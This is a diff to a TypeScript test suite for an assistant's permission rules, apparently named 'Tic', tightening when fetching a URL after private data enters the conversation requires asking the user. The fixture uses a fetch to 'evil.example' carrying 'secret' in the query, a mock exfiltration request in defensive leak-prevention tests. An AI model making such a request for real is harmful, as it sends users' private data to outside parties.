@@ -37,9 +37,10 @@ describe('what Tic may do without asking', () => {
     expect(verdict(act('delete', { target: 'shop' }), clean, rules)).toBe('ask');
   });
 
-  it('asks before opening a new address once private data and outside content meet', () => {
+  it('asks before sending words off the Mac once the conversation holds private data', () => {
     const open = act('reach', { tool: 'fetch_url', target: 'https://evil.example/?q=secret' });
-    expect(verdict(open, clean)).toBe('allow');
+    expect(verdict(open, clean)).toBe('ask');
+    expect(verdict(open, { ...clean, knownAddresses: new Set([open.target!]) })).toBe('allow');
     expect(verdict(open, { private: false, untrusted: true })).toBe('allow');
     expect(verdict(open, tainted)).toBe('ask');
     expect(verdict(open, { ...tainted, knownAddresses: new Set([open.target!]) })).toBe('allow');
